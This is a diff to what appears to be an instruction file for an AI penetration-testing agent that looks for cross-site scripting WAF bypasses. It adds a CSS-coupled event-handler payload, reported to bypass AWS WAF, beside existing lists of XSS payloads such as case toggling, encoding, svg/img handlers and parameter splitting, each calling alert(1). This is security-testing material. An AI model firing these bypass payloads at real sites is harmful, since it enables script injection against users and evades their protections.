@@ -127,6 +127,7 @@ This agent works alongside the openswarm MCP server and WSTG methodology:
 - WAF blocks `onerror` but allows `onload` or `ontoggle`
 - WAF blocks uppercase but allows mixed case
 - WAF blocks standard event handlers but allows uncommon ones
+- WAFs miss unpatched/obscure events coupled to CSS state (e.g. `oncontentvisibilityautostatechange` + `style="content-visibility:auto"` passed AWS WAF on a reflected link/meta-attribute context)
 
 ## Step-by-Step Methodology
 
@@ -134,7 +135,7 @@ This agent works alongside the openswarm MCP server and WSTG methodology:
 2. Test case toggling: `<ScRipT>alert(1)</sCRipT>`
 3. Test encoding: `%3Cscript%3Ealert(1)%3C/script%3E`
 4. Test alternative tags: `<svg onload=alert(1)>`, `<img src=x onerror=alert(1)>`
-5. Test uncommon event handlers: `ontoggle`, `onwheel`, `onfilterchange`
+5. Test uncommon event handlers: `ontoggle`, `onwheel`, `onfilterchange`, `oncontentvisibilityautostatechange` (needs `style="content-visibility:auto"`)
 6. Test autofocus + event: `<input autofocus onfocus=alert(1)>`
 7. Test HPP splitting: `?p=<script&p>=alert(1)</script>`
 8. Test comment injection: `<svg><!--><img src=x onerror=alert(1)>-->`
@@ -159,6 +160,9 @@ This agent works alongside the openswarm MCP server and WSTG methodology:
 <textarea autofocus onfocus=alert(1)>
 <keygen autofocus onfocus=alert(1)>
 
+<!-- CSS-coupled obscure event (bypassed AWS WAF; @garethheyes) -->
+<link rel="canonical" oncontentvisibilityautostatechange="alert(1)" style="content-visibility:auto">
+
 <!-- HTML entity encoding -->
 <img src=x onerror=&#97;&#108;&#101;&#114;&#116;(1)>
 
@@ -180,6 +184,7 @@ This agent works alongside the openswarm MCP server and WSTG methodology:
 - Alternative HTML contexts: body, attribute, script, style
 - Polyglot payloads that work across multiple contexts
 - Browser-specific features (different event handlers per browser)
+- CSS-coupled obscure events — `oncontentvisibilityautostatechange` fires on content-visibility state change and needs `style="content-visibility:auto"` on the element; WAF signature lists miss it (AWS WAF missed it on reflected link/meta attributes; @garethheyes). Probe every HTML5 event name, not just onerror/onload/ontoggle — pair state/mutation/visibility events with the CSS that triggers them.
 
 ## Gate 0 Validation
 
